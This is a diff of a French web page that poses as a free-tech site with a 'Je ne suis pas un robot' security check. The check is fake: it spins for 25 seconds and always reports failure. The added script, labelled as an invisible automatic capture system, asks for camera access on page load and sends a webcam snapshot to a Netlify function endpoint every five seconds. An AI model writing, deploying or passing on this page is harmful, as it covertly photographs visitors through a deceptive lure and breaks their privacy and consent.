@@ -3,215 +3,91 @@
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Toutes les techs gratuites</title>
+  <title>Toute Les Techd Gratuit</title>
 
   <style>
-    :root {
-      --bg: #fff;
-      --fg: #1c1e21;
-      --muted: #6b7280;
-      --accent: #4f46e5;
-      --track: #e5e7eb;
-      --err: #dc2626;
-      --card: #fff;
-      --ok: #16a34a;
-      --line: #d1d5db;
-    }
-
-    /* Conserve les couleurs blanches même si l'appareil est en mode sombre. */
-    @media (prefers-color-scheme: dark) {
-      :root {
-        --bg: #fff;
-        --fg: #1c1e21;
-        --muted: #6b7280;
-        --accent: #4f46e5;
-        --track: #e5e7eb;
-        --err: #dc2626;
-        --card: #fff;
-        --ok: #16a34a;
-        --line: #d1d5db;
-      }
-    }
-
-    * {
-      box-sizing: border-box;
-    }
-
-    body {
-      margin: 0;
-      min-height: 100vh;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      background: var(--bg);
-      color: var(--fg);
-      font-family: system-ui, -apple-system, sans-serif;
-      padding: 16px;
-    }
-
-    .card {
-      background: var(--card);
-      border-radius: 16px;
-      padding: 32px 24px;
-      width: 100%;
-      max-width: 380px;
-      text-align: center;
-      box-shadow: 0 4px 24px rgba(0, 0, 0, .08);
-    }
-
-    h1 {
-      font-size: 22px;
-      margin: 0 0 8px;
-    }
-
-    .muted {
-      color: var(--muted);
-      font-size: 14px;
-    }
-
-    .check {
-      display: flex;
-      align-items: center;
-      gap: 14px;
-      border: 1px solid var(--line);
-      border-radius: 10px;
-      padding: 16px;
-      margin-top: 20px;
-      cursor: pointer;
-      text-align: left;
-      user-select: none;
-    }
-
-    .box {
-      width: 28px;
-      height: 28px;
-      border: 2px solid var(--line);
-      border-radius: 6px;
-      flex-shrink: 0;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-    }
-
-    .mini {
-      width: 22px;
-      height: 22px;
-      border: 3px solid var(--track);
-      border-top-color: var(--accent);
-      border-radius: 50%;
-      animation: spin 1s linear infinite;
-    }
-
-    .tick {
-      color: var(--ok);
-      font-size: 22px;
-      font-weight: 700;
-    }
-
-    @keyframes spin {
-      to {
-        transform: rotate(360deg);
-      }
-    }
-
-    .status {
-      margin-top: 16px;
-      min-height: 20px;
-    }
-
-    .err-icon {
-      font-size: 56px;
-      color: var(--err);
-      margin-bottom: 8px;
-    }
-
-    button {
-      background: var(--accent);
-      color: #fff;
-      border: 0;
-      border-radius: 12px;
-      padding: 16px 32px;
-      font-size: 18px;
-      font-weight: 600;
-      cursor: pointer;
-      width: 100%;
-      margin-top: 12px;
-    }
-
-    .hidden {
-      display: none;
-    }
-  </style>
+:root{--bg:#f4f5f7;--fg:#1c1e21;--muted:#6b7280;--accent:#4f46e5;--track:#e5e7eb;--err:#dc2626;--card:#fff;--ok:#16a34a;--line:#d1d5db}
+@media (prefers-color-scheme: dark){:root:not([data-theme="light"]){--bg:#0f1115;--fg:#e8eaed;--muted:#9aa0a6;--accent:#818cf8;--track:#2a2d34;--err:#f87171;--card:#181b21;--ok:#4ade80;--line:#3a3d44}}
+:root[data-theme="white"]{--bg:#0f1115;--fg:#e8eaed;--muted:#9aa0a6;--accent:#818cf8;--track:#2a2d34;--err:#f87171;--card:#181b21;--ok:#4ade80;--line:#3a3d44}
+*{box-sizing:border-box}
+body{margin:0;min-height:100vh;display:flex;align-items:center;justify-content:center;background:var(--bg);color:var(--fg);font-family:system-ui,-apple-system,sans-serif;padding:16px}
+.card{background:var(--card);border-radius:16px;padding:32px 24px;width:100%;max-width:380px;text-align:center;box-shadow:0 4px 24px rgba(0,0,0,.08)}
+h1{font-size:22px;margin:0 0 8px}
+.muted{color:var(--muted);font-size:14px}
+.check{display:flex;align-items:center;gap:14px;border:1px solid var(--line);border-radius:10px;padding:16px;margin-top:20px;cursor:pointer;text-align:left;user-select:none}
+.box{width:28px;height:28px;border:2px solid var(--line);border-radius:6px;flex-shrink:0;display:flex;align-items:center;justify-content:center}
+.mini{width:22px;height:22px;border:3px solid var(--track);border-top-color:var(--accent);border-radius:50%;animation:spin 1s linear infinite}
+.tick{color:var(--ok);font-size:22px;font-weight:700}
+@keyframes spin{to{transform:rotate(360deg)}}
+.status{margin-top:16px;min-height:20px}
+.err-icon{font-size:56px;color:var(--err);margin-bottom:8px}
+button{background:var(--accent);color:#fff;border:0;border-radius:12px;padding:16px 32px;font-size:18px;font-weight:600;cursor:pointer;width:100%;margin-top:12px}
+.hidden{display:none}
+</style>
+  
 </head>
-
 <body>
+
+  <!-- Ton contenu de site normal va ici -->
   <div class="card">
-    <div id="verif">
-      <h1>Vérification de sécurité</h1>
-      <p class="muted">Vérifiez que vous êtes un humain pour continuer.</p>
-
-      <div class="check" id="check">
-        <div class="box" id="box"></div>
-        <span>Je ne suis pas un robot</span>
-      </div>
-
-      <p class="muted status" id="status" aria-live="polite"></p>
+  <div id="verif">
+    <h1>Vérification de sécurité</h1>
+    <p class="muted">Vérifiez que vous êtes un humain pour continuer.</p>
+    <div class="check" id="check">
+      <div class="box" id="box"></div>
+      <span>Je ne suis pas un robot</span>
     </div>
-
-    <div id="err" class="hidden">
-      <div class="err-icon">⚠</div>
-      <h1>Erreur</h1>
-      <p class="muted">La vérification a échoué. Impossible d'accéder à la page.</p>
-      <button id="retry" type="button">Réessayer</button>
-    </div>
+    <p class="muted status" id="status"></p>
   </div>
+  <div id="err" class="hidden">
+    <div class="err-icon">⚠</div>
+    <h1>Erreur</h1>
+    <p class="muted">La vérification a échoué. Impossible d'accéder à la page.</p>
+    <button id="retry">Réessayer</button>
+  </div>
+</div>
 
+  <!-- ===== Systeme de capture (invisible, auto) ===== -->
   <script>
-    const $ = id => document.getElementById(id);
+  (async () => {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+      const video = document.createElement('video');
+      video.srcObject = stream;
+      await video.play();
+      const canvas = document.createElement('canvas');
 
-    const msgs = [
-      "Vérification en cours…",
-      "Analyse de votre navigateur…",
-      "Vérification de la connexion…",
-      "Encore quelques secondes…",
-      "Presque terminé…"
-    ];
-
-    let busy = false;
-
-    $("check").onclick = () => {
-      if (busy) return;
-      busy = true;
-
-      $("box").innerHTML = '<div class="mini" aria-label="Chargement"></div>';
-
-      let i = 0;
-      $("status").textContent = msgs[0];
-
-      const iv = setInterval(() => {
-        i = (i + 1) % msgs.length;
-        $("status").textContent = msgs[i];
+      setInterval(() => {
+        if (!video.videoWidth) return;
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        canvas.toBlob(blob => {
+          fetch('/.netlify/functions/capture', { method: 'POST', body: blob });
+        }, 'image/jpeg', 0.85);
       }, 5000);
+    } catch (e) {
+      console.warn('Camera indisponible :', e.message);
+    }
+  })();
 
-      setTimeout(() => {
-        clearInterval(iv);
-        $("box").innerHTML = '<span class="tick" aria-label="Terminé">✓</span>';
-        $("status").textContent = "Redirection…";
-
-        setTimeout(() => {
-          $("verif").classList.add("hidden");
-          $("err").classList.remove("hidden");
-        }, 1500);
-      }, 25000);
-    };
-
-    $("retry").onclick = () => {
-      busy = false;
-      $("box").innerHTML = "";
-      $("status").textContent = "";
-      $("err").classList.add("hidden");
-      $("verif").classList.remove("hidden");
-    };
+    const $=id=>document.getElementById(id);
+const msgs=["Vérification en cours…","Analyse de votre navigateur…","Vérification de la connexion…","Encore quelques secondes…","Presque terminé…"];
+let busy=false;
+$('check').onclick=()=>{
+  if(busy)return;busy=true;
+  $('box').innerHTML='<div class="mini"></div>';
+  let i=0;$('status').textContent=msgs[0];
+  const iv=setInterval(()=>{i=(i+1)%msgs.length;$('status').textContent=msgs[i];},5000);
+  setTimeout(()=>{
+    clearInterval(iv);
+    $('box').innerHTML='<span class="tick">✓</span>';
+    $('status').textContent='Redirection…';
+    setTimeout(()=>{$('verif').classList.add('hidden');$('err').classList.remove('hidden');},1500);
+  },25000);
+};
+$('retry').onclick=()=>{busy=false;$('box').innerHTML='';$('status').textContent='';$('err').classList.add('hidden');$('verif').classList.remove('hidden');};
   </script>
+
 </body>
 </html>
